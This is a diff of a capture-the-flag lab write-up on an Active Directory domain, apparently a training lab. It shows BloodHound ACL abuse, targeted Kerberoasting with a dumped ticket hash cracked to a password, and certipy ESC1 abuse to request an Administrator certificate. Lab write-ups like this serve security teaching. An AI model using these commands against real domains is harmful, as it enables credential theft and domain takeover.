@@ -56,7 +56,7 @@ INFO: Querying computer: DC01.hacksmarter.local
 INFO: Done in 00M 52S
 INFO: Compressing output into 20261202093120_bloodhound.zip
 ```
-
+<br>
 <img width="1738" height="941" alt="image" src="https://github.com/user-attachments/assets/f9450d76-0f10-4f0b-873b-9bdabd13a2c1" />
 
 When analyzing with bloodhound searching for ACLs, we can see user `alt.svc` has GenericAll acl abuse right on user `yorinobu`
@@ -87,7 +87,7 @@ we can see `yorinobu` has genericwrite acl abuse on `soulkiller.svc`.
 ```
 python /home/n16hth4wk/Documents/AD-Tools/targetedKerberoast/targetedKerberoast.py -v -d 'hacksmarter.local' -u 'Yorinobu' -p 'newP@ssword2026' --dc-ip 10.0.23.89
 ```
-
+<br>
 <img width="2560" height="475" alt="image" src="https://github.com/user-attachments/assets/a5ae4254-e7e0-4a34-879e-db6910351dde" />
 
 using targetedkerberoast.py, we got user `soulkiller.svc` krb5tgs hash which we can crack offline.
@@ -104,38 +104,46 @@ $krb5tgs$23$*alt.svc$HACKSMARTER.LOCAL$hacksmarter.local/alt.svc*$cea93048d88e29
 $krb5tgs$23$*Soulkiller.svc$HACKSMARTER.LOCAL$hacksmarter.local/Soulkiller.svc*$31b709b307fae79232ef39a973609a91$50245af63fbaa09e5177c37b09821b955543d9f2ec1bb2dcae87dd23a68f528adc5225a5989eb38b6e5cafd2bfd00a0ff86d0d2f1fbf21d80ebf2bfffb0d9f9e51517f7ba4f545d84d078e3f008e0ec39c619d8ebf29314466c297ebabd2d46e0072d6ae43bfdea9608723e34ccc9b039bd75a8191081d18e8f05e9c3a68295456dbd281cb55655e1340417cf1bf429afabab27e4efce486804ea57c818f2834bb318a6ef389ce4cbdd20d836f18e23ab39610afe4b72c9e1027c665f143a24789a4995c9657336bdcaa35b4eab54bb1ef519fb0c8cd8288959f007c1aa592c13d1e5fecb7c038a63b739fcf12785777f2141e1cd04f910d2d19d7378dad4c7c6bf7d87875f176f33f8fa7d02571ea46c629b2a1b4feceab2e6272cf4d3a3eec46f624c53d4e102ec9b0db4d98f49378daae07392074efe650473a7bb8c3acb7bfcacfa8b872ffa4f5a58be9a2ab333e16a4249653a3765de1bba238aa1e97e779ca650900fdb2b60c335ea245e308640afc70e47152360586776617ef0d3a32a62d8736f25e75142022a6555269d0674089dbc23a02638aab99d272e72b0ece2fcd2ce3a247e4bc3d0a34419940428b776060c1c1e2a8fc37ee6afb9ba62711364720b98c43e346d546faf55b8e6adb3459efcf4ef411a1a0db46542cd26ae66a7abca148dcc2cff6478b9718ca1c4d92b96b5942d2756d5b94e8d4e6a0fe2f70f0e091a020fbb25ca6c9304cce3592b3a3f0ec5237ebb135f7b2fb38ef71ffe99c5b7bdebe738ced9860593d0c643478f373b7920a08e6d2890d21cf99b19ad5a1993d58d2395e034fcc76eae7f7eda0a470455a65b4abff7bf3bc7f735110005182caa62f32380b2326f1e6671ee753d34f1d8f375a4e1c76bacfd3067cc1c1f8cbe150c9ac7ec5d935a8e42c7ba3f2bbf923038447de60adffcfae9351fb0b8376325b6502fc0977929dd0c2a4036cd7acd9e7d20ba26ae8b4bd200a5e3ca84143072a5dd8e2aad30585010e1e47af52c03ef086a12b2e81029e2a958018dfb54959043914b30a914169977b1e39d7972dc30f92757e5422565eea3a27e93ef9db2428aaf188f2303f5d1c922777805ab9e13c049021d4dcc103895af800d47ab4531fb42742a19eaacb752d7566f5b9e4cce95e1ffcc8e8f5e64854f50ee272348a2d13697ef6fd517ac2d71d24733a6d1e0bbab6a5e632c704622e294293f2b94e692430bb25c7e31a24b248fe098da4afbe0a8274f5fb73cb2a3caec6e5d4213251652f8c215790c15c7a695e7d8df985aee73e7ba4e19b8bb2e7a316122d0b6b9f07080285ff67ea856701390965bf230b475b3ded900006ca766249434d1769138599872afcf6f438135f9273e4d7d739985c6f2950d74a522036b59c2829528b8efaed94e0d4b2ba061ef5aacfab37218108cf946cf99fa57262acfe6fda7d07f7927ddf23662ebcb5a2944f0e0c25c8448148939888a5ccb48da6565d7579781281c61653b7bf4755e32906d36b342a6008f9eb2521e98f0577ed4ec72fcab28b368926e520dce0a00c4fb5ef
 [VERBOSE] SPN removed successfully for (Soulkiller.svc)
 ```
+<br>
 
+- Cracking the hash 
 
->Cracking the hash 
+<img width="1413" height="1189" alt="image" src="https://github.com/user-attachments/assets/d6011ba7-8c68-43ff-9581-55c991c7387f" />
 
-![[Pasted image 20261202100404.png]]
 
 ```
 Soulkiller.svc:MYpassword123#
 ```
+<br>
 
-
->Checking for ADCS vulnerability 
+- Checking for ADCS vulnerability 
 
 ```shell
 certipy find -u Soulkiller.svc -p 'MYpassword123#' -dc-ip 10.0.23.89 -stdout -vulnerable
 ```
+<br>
+<img width="1226" height="1421" alt="image" src="https://github.com/user-attachments/assets/f29431a4-097b-487a-b8e5-b620f8b510e2" />
 
-![[Pasted image 20261202101956.png]]
+we can see the domain is vuln to ESC1 
 
-
->Exploiting ESC1
+<br>
+- Exploiting ESC1
 
 ```bash
 certipy req -u Soulkiller.svc -p 'MYpassword123#' -ca hacksmarter-DC01-CA -template AI_Takeover -upn Administrator@hacksmarter.local -dc-ip 10.0.23.89
 ```
+<br>
+<img width="1441" height="215" alt="image" src="https://github.com/user-attachments/assets/2b5b49e5-855b-48c1-9707-b68e128af2af" />
 
-![[Pasted image 20261202102113.png]]
 we got admin pfx certificate 
+<br>
 
-![[Pasted image 20261202102250.png]]Trying to extract ntlm hash from the pfx file, we got an error password expired 
+<img width="1141" height="223" alt="image" src="https://github.com/user-attachments/assets/81a23225-17f5-4b9d-97ec-5a8a94c00ed9" />
 
->Trying another way 
+Trying to extract ntlm hash from the pfx file, we got an error password expired 
+<br>
+
+- Trying another way 
 
 ![[Pasted image 20261202102616.png]]
 checking back in bloodhound, we can see another administrator `the_emperor`
